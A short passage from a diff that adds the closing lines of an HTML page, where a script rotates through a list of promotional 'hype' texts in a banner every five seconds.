+			hypeIdx = (hypeIdx + 1) % hypeTexts.length;
+			$("hypeStrip").textContent = hypeTexts[hypeIdx];
+		}, 5000);
+	</script>
+</body>
+</html>
